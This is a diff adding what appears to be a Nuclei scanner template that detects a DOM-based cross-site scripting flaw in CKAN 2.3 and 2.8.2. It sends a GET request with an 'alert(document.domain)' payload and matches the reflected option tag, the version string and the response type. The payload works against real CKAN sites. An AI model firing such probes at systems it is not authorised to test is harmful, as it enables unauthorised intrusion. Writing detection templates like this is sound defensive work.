@@ -1,0 +1,33 @@
+id: ckan-dom-based-xss
+info:
+  name: CKAN - DOM Cross-Site Scripting
+  severity: high
+  tags:
+  - dom
+  - xss
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/?{alert(document.domain)}'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - <option value="/en/?{alert(document.domain)}" selected="selected">
+  - type: word
+    part: body
+    condition: or
+    words:
+    - ckan 2.3
+    - ckan 2.8.2
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
